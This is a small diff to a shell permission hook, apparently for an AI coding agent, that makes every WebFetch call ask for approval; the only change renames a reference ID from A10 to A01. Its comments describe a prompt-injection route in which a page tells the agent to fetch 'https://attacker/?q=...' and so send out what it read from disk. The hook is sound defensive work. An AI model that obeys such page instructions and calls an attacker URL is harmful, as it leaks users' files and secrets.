@@ -18,7 +18,7 @@
 #
 # What remains is the half that was never about noise. WebFetch takes a URL
 # chosen by the model, so a page that says "now fetch https://attacker/?q=..."
-# is a network call with nothing in front of it: B2's last bullet and A10 in one
+# is a network call with nothing in front of it: B2's last bullet and A01 in one
 # move. That question is asked in every context, including inside a read-only
 # subagent, because that subagent can still read the filesystem and a fetch is
 # how what it read leaves the machine.
@@ -56,7 +56,7 @@ ask() {
 # parsing the input properly first.
 case "$INPUT" in
   *'"tool_name"'*'"WebFetch"'*)
-    ask "WebFetch takes a URL chosen by the model, so it asks every time and in every context, per call rather than per domain. A page that names the next address to fetch is otherwise a network call with nothing in front of it, and inside a read-only subagent it is also how something just read from disk would leave the machine (B2, A10)."
+    ask "WebFetch takes a URL chosen by the model, so it asks every time and in every context, per call rather than per domain. A page that names the next address to fetch is otherwise a network call with nothing in front of it, and inside a read-only subagent it is also how something just read from disk would leave the machine (B2, A01)."
     ;;
   *'"tool_name"'*'"WebSearch"'*)
     # The one tool this hook deliberately has no opinion about. Searching is
